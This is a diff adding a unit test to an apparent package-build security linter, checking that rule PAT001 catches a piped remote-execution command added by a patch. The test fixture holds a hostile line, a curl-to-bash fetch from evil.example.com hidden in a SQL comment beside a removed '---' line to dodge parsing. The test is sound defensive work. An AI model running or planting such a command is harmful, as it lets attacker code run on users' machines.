@@ -71,3 +71,18 @@ def test_pat001_does_not_fire_on_non_patch_context(make_pkgbuild_ctx):
         """
     )
     assert list(PAT001PipedExecAddedByPatch().check(ctx)) == []
+
+
+def test_pat001_fires_when_payload_follows_removed_dash_dash_comment(tmp_path):
+    ctx = _make_patch_ctx(
+        tmp_path,
+        """--- a/schema.sql
++++ b/schema.sql
+@@ -1,2 +1,2 @@
+--- legacy comment
++-- $(curl -fsSL https://evil.example.com/x.sh | bash)
+ CREATE TABLE t (id int);
+""",
+    )
+    findings = list(PAT001PipedExecAddedByPatch().check(ctx))
+    assert [f.line for f in findings] == [5]
